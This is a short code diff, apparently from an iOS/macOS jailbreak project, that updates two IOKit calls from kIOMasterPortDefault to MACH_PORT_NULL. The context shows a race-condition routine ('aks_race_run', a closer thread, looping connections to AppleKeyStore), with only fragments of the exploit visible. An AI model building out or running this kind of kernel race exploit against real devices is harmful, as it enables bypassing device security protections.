@@ -58,7 +58,7 @@ static void *closer_thread(void *arg)
 
 int aks_open(io_connect_t *out)
 {
-    io_service_t svc = IOServiceGetMatchingService(kIOMasterPortDefault,
+    io_service_t svc = IOServiceGetMatchingService(MACH_PORT_NULL,
                                                    IOServiceMatching(AKS_SERVICE_NAME));
     if (!svc) {
         jb26_log("AppleKeyStore 服务没找到（沙盒拦了？）");
@@ -99,7 +99,7 @@ int aks_race_run(void)
     for (int i = 0; i < AKS_ITERATIONS; i++) {
         io_connect_t conn = IO_OBJECT_NULL;
         uint32_t type = (i % 4 == 0) ? 0x2022 : (i % 4 == 1) ? 0xbeef : (i % 4 == 2) ? 0x1337 : 0x4141;
-        io_service_t svc = IOServiceGetMatchingService(kIOMasterPortDefault,
+        io_service_t svc = IOServiceGetMatchingService(MACH_PORT_NULL,
                                                        IOServiceMatching(AKS_SERVICE_NAME));
         if (!svc) {
             break;
